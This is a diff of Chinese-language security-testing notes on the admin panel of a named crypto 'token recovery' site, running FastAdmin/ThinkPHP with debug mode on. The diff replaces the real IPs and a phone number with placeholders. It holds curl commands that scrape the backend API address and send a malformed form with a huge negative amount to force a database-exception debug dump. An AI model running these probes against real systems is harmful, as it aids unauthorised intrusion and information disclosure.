@@ -6,8 +6,8 @@
 ## 目标形状
 
 ```
-admin.waifa.lat  154.23.175.61   内网 10.0.4.2
-admin.waifa.mom  154.23.175.241  内网 10.0.4.3
+admin.waifa.lat  192.0.2.61   内网 10.0.4.2
+admin.waifa.mom  192.0.2.241  内网 10.0.4.3
 Nginx 1.26.1 + 宝塔免费版 WAF + FastAdmin(ThinkPHP 5.0.28) + PHP-FPM
 APP_DEBUG = 1
 端口 22 / 80 / 443 / 888(phpMyAdmin,全403) / 8888(全404)
@@ -24,7 +24,7 @@ APP_DEBUG = 1
 ### 1) 前台 SPA → 后端地址
 
 ```bash
-curl -sk -H 'Host: www.waifa.lat' 'https://154.23.175.61/assets/index-<hash>.js' \
+curl -sk -H 'Host: www.waifa.lat' 'https://192.0.2.61/assets/index-<hash>.js' \
   | grep -oE 'https://[^"]+' | grep -i waifa
 # => https://admin.waifa.lat/api     (axios baseURL)
 ```
@@ -67,7 +67,7 @@ description长度不能超过 1000 / platformName…100 / cryptoAddress…255 / 
 
 ```bash
 curl -sk -X POST https://admin.waifa.mom/api/index/tokenRecovery \
-  -d 'recoveryType=trc20&platformName=t&platformLink=https://t.com&assetType=USDT&blockchainNetwork=trc20&cryptoAddress=T001&amountLost=-99999999999999999999999999&proofOfOwnership=t&assetLocation=t&phoneNumber=<PHONE-REDACTED>&description=t&submit_time=2026-09-29 17:00:00'
+  -d 'recoveryType=trc20&platformName=t&platformLink=https://t.com&assetType=USDT&blockchainNetwork=trc20&cryptoAddress=T001&amountLost=-99999999999999999999999999&proofOfOwnership=t&assetLocation=t&phoneNumber=13800000001&description=t&submit_time=2026-09-29 17:00:00'
 ```
 
 回 `object(think\exception\PDOException)#19` 的 **var_dump**（不是 HTML 调试页），含：
